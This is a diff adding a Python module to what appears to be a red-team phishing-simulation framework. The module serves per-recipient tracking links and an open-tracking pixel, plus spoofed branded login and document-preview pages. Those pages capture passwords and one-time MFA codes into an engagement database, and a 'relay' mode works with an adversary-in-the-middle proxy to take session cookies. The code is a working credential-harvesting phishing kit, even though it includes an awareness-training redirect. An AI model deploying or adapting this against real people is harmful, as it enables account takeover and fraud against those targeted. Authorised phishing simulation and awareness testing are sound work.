@@ -1,0 +1,265 @@
+"""Landing pages: tracking links, credential capture, document-preview flow.
+
+Two operational modes:
+
+* ``store``  — credentials are written to the engagement DB (lab / awareness mode).
+* ``relay``  — the page is cosmetic; the real authentication happens through the
+               AiTM proxy, which captures the session cookie instead of the password.
+
+Every hit is attributable to a recipient token, so click and capture rates are
+per-person and per-variant rather than aggregate guesses.
+"""
+from __future__ import annotations
+
+import base64
+import datetime as dt
+import html
+import secrets
+from dataclasses import dataclass, field
+from pathlib import Path
+from typing import Any
+
+from jinja2 import Environment, FileSystemLoader, select_autoescape
+
+from ..db import Store
+from ..net.web import HttpServer, Request, Response, Router
+from ..util import log, now
+
+TEMPLATES = Path(__file__).with_name("templates")
+PIXEL = base64.b64decode(
+    "R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7"
+)
+
+
+@dataclass
+class LandingConfig:
+    campaign: str
+    engagement: str = ""               # when set, campaign lookup is engagement-scoped
+    host: str = "0.0.0.0"
+    port: int = 8080
+    external_base: str = ""            # public URL used in links, e.g. https://login.example
+    brand: str = "Contoso"
+    product: str = "Workplace"
+    theme: str = "login"               # login | doc
+    mode: str = "store"                # store | relay
+    redirect_after: str = ""           # real IdP / intranet URL; empty shows an error page
+    education_url: str = ""            # awareness mode: send to training after capture
+    accent: str = "#0f6cbd"
+    certfile: str = ""
+    keyfile: str = ""
+    document: dict[str, Any] = field(default_factory=dict)
+
+
+class Landing:
+    def __init__(self, store: Store, cfg: LandingConfig) -> None:
+        self.store = store
+        self.cfg = cfg
+        if cfg.engagement:
+            eng = store.engagement(cfg.engagement)
+            if not eng:
+                raise SystemExit(f"engagement '{cfg.engagement}' not found; create it first")
+            self.campaign = store.campaign(cfg.campaign, int(eng["id"]))
+        else:
+            self.campaign = store.campaign(cfg.campaign)
+        if not self.campaign:
+            raise SystemExit(f"campaign '{cfg.campaign}' not found; create it first")
+        self.env = Environment(
+            loader=FileSystemLoader(str(TEMPLATES)),
+            autoescape=select_autoescape(["html"]),
+        )
+        self.router = Router()
+        self._wire()
+        self.server = HttpServer(
+            self.router, cfg.host, cfg.port, certfile=cfg.certfile or None,
+            keyfile=cfg.keyfile or None, audit=self._audit,
+        )
+
+    # ------------------------------------------------------------------ helpers
+    def _token(self, req: Request, params: dict[str, str]) -> str:
+        return (params.get("token") or req.query.get("t", [""])[0]
+                or req.cookies.get("segf_t", ""))
+
+    def _target(self, tok: str) -> dict[str, Any] | None:
+        target = self.store.target_by_token(tok) if tok else None
+        if target is not None and int(target["campaign_id"]) != int(self.campaign["id"]):
+            return None  # token belongs to a different campaign instance
+        return target
+
+    def _render(self, name: str, **ctx: Any) -> Response:
+        page = self.env.get_template(name).render(**ctx)
+        return Response.html(page, headers={
+            "Cache-Control": "no-store, no-cache, must-revalidate",
+            "Pragma": "no-cache",
+            "X-Frame-Options": "DENY",
+        })
+
+    def _record(self, tok: str, kind: str, req: Request, data: dict | None = None) -> None:
+        target = self._target(tok)
+        if not target or tok == "preview":
+            return
+        campaign_id = int(target["campaign_id"])
+        if kind in ("open", "click", "credentials", "otp") and \
+                self.store.capture_exists(campaign_id, tok, kind):
+            return  # one capture per recipient per transition (scanner safe)
+        self.store.add_capture(
+            campaign_id=campaign_id, kind=kind, data=data or {}, token_=tok,
+            person_id=target["person_id"], ip=req.remote_ip, ua=req.ua[:250],
+        )
+        self.store.event("INFO", "landing", f"{kind} captured",
+                         {"token": tok, "ip": req.remote_ip},
+                         engagement_id=int(target.get("engagement_id") or self.campaign["engagement_id"]))
+
+    def _token_cookie(self, tok: str) -> str:
+        secure = "; Secure" if self.cfg.external_base.startswith("https") else ""
+        return f"segf_t={tok}; Path=/; HttpOnly; SameSite=Lax{secure}"
+
+    def _link(self, tok: str) -> str:
+        base = self.cfg.external_base.rstrip("/") or f"http://{self.cfg.host}:{self.cfg.port}"
+        return f"{base}/t/{tok}"
+
+    # ------------------------------------------------------------------ routes
+    def _wire(self) -> None:
+        r = self.router
+
+        @r.route("GET", "/health")
+        def health(req: Request, p: dict) -> Response:
+            return Response.json({"ok": True, "campaign": self.cfg.campaign})
+
+        @r.route("GET", r"/px/(?P<token>[a-z0-9]+)\.gif")
+        def pixel(req: Request, p: dict) -> Response:
+            self.store.mark_target(p["token"], "opened_at")
+            self._record(p["token"], "open", req)
+            return Response(200, PIXEL, {"Content-Type": "image/gif", "Cache-Control": "no-store"})
+
+        @r.route("GET", r"/t/(?P<token>[a-z0-9]+)")
+        def click(req: Request, p: dict) -> Response:
+            tok = p["token"]
+            target = self._target(tok)
+            if not target:
+                return self._render("error.html", title="Link not found",
+                                    message="This link is not valid or has expired.")
+            self.store.mark_target(tok, "clicked_at")
+            self._record(tok, "click", req)
+            first = (target.get("name") or "").split(" ")[0] or target["email"].split("@")[0]
+            if self.cfg.theme == "doc":
+                resp = self._render("doc_preview.html",
+                                    doc_name=self.cfg.document.get("name", "Shared document.pdf"),
+                                    doc_title=self.cfg.document.get("title", "Document preview"),
+                                    doc_intro=self.cfg.document.get("intro", "The document below has been shared with you."),
+                                    doc_body=self.cfg.document.get("body", "Open the document to read the full content."),
+                                    owner=self.cfg.document.get("owner", "Project Office"),
+                                    modified=dt.date.today().strftime("%d %b %Y"),
+                                    brand=self.cfg.brand, accent=self.cfg.accent,
+                                    action=f"/login?t={tok}", first_name=first)
+            else:
+                resp = Response.redirect(f"/login?t={tok}")
+            resp.headers["Set-Cookie"] = self._token_cookie(tok)
+            return resp
+
+        @r.route("GET", r"/login")
+        def login_page(req: Request, p: dict) -> Response:
+            # Clicked state is marked only by the tracking-link route.
+            tok = self._token(req, p)
+            target = self._target(tok)
+            return self._render(
+                "login.html", brand=self.cfg.brand, product=self.cfg.product,
+                heading="Sign in", token=tok,
+                user_email=target["email"] if target else "",
+                action=f"/login?t={tok}", accent=self.cfg.accent,
+                error=req.query.get("e", [""])[0],
+            )
+
+        @r.route("POST", r"/login")
+        def login_post(req: Request, p: dict) -> Response:
+            form = req.form
+            tok = form.get("t", "") or self._token(req, p)
+            target = self._target(tok)
+            if not target:
+                return self._render("error.html", title="Session expired",
+                                    message="Please reopen the link from your email.")
+            creds = {"login": form.get("login", ""), "password": form.get("password", ""),
+                     "path": req.path}
+            if not creds["login"].strip() or not creds["password"]:
+                return self._render(
+                    "login.html", brand=self.cfg.brand, product=self.cfg.product,
+                    heading="Sign in", token=tok, user_email=target["email"],
+                    action=f"/login?t={tok}", accent=self.cfg.accent,
+                    error="Enter your email and password to continue.")
+            self.store.mark_target(tok, "cred_at")
+            self._record(tok, "credentials", req, creds)
+            log().info("landing", "credential pair captured", login=creds["login"], ip=req.remote_ip)
+            if self.cfg.education_url:
+                return Response.redirect(self.cfg.education_url)
+            if self.cfg.mode == "relay":
+                # Credentials are only useful against the live IdP through the proxy.
+                return Response.redirect(self.cfg.redirect_after or "/o/expired")
+            refresh = f"4;url={self.cfg.redirect_after}" if self.cfg.redirect_after else 0
+            return self._render("success.html", heading="Signing you in",
+                                message="Completing sign-in and returning you to your document.",
+                                accent=self.cfg.accent, refresh=refresh)
+
+        @r.route("GET", "/o/expired")
+        def expired(req: Request, p: dict) -> Response:
+            return self._render("error.html", title="This link has expired",
+                                message="Return to your email and open the document again.")
+
+        @r.route("GET", r"/o/(?P<token>[a-z0-9]+)")
+        def outbound(req: Request, p: dict) -> Response:
+            return Response.redirect(self.cfg.redirect_after or "/o/expired")
+
+        @r.route("GET", r"/mfa")
+        def mfa_page(req: Request, p: dict) -> Response:
+            tok = self._token(req, p)
+            target = self._target(tok)
+            if not target:
+                return self._render("error.html", title="Session expired")
+            return self._render("mfa.html", brand=self.cfg.brand, token=tok,
+                                action=f"/mfa?t={tok}", accent=self.cfg.accent,
+                                error=req.query.get("e", [""])[0])
+
+        @r.route("POST", r"/mfa")
+        def mfa_post(req: Request, p: dict) -> Response:
+            form = req.form
+            tok = form.get("t", "") or self._token(req, p)
+            target = self._target(tok)
+            if not target:
+                return self._render("error.html", title="Session expired")
+            code = (form.get("code") or form.get("otp") or "").strip()
+            if not code:
+                return self._render("mfa.html", brand=self.cfg.brand, token=tok,
+                                    action=f"/mfa?t={tok}", accent=self.cfg.accent,
+                                    error="Enter the verification code to continue.")
+            self.store.mark_target(tok, "otp_at")
+            self._record(tok, "otp", req, {"code": code, "path": req.path})
+            log().info("landing", "OTP captured", ip=req.remote_ip)
+            if self.cfg.education_url:
+                return Response.redirect(self.cfg.education_url)
+            if self.cfg.redirect_after:
+                return Response.redirect(self.cfg.redirect_after)
+            return self._render("success.html", heading="Signing you in",
+                                message="Completing sign-in and returning you to your document.",
+                                accent=self.cfg.accent, refresh=0)
+
+    # ------------------------------------------------------------------ audit
+    def _audit(self, req: Request, resp: Response) -> None:
+        log().info("landing", f"{req.method} {req.path} -> {resp.status}",
+                   ip=req.remote_ip, ua=req.ua[:120])
+
+    # ------------------------------------------------------------------ lifecycle
+    def start(self):
+        return self.server.start()
+
+    def serve_forever(self) -> None:
+        self.server.serve_forever()
+
+
+def links_for_campaign(store: Store, campaign_name: str, base: str,
+                       engagement_id: int | None = None) -> list[dict[str, str]]:
+    camp = store.campaign(campaign_name, engagement_id)
+    if not camp:
+        raise SystemExit(f"campaign '{campaign_name}' not found")
+    out = []
+    for t in store.targets(camp["id"]):
+        out.append({"email": t["email"], "name": t["name"], "token": t["token"],
+                    "link": f"{base.rstrip('/')}/t/{t['token']}"})
+    return out
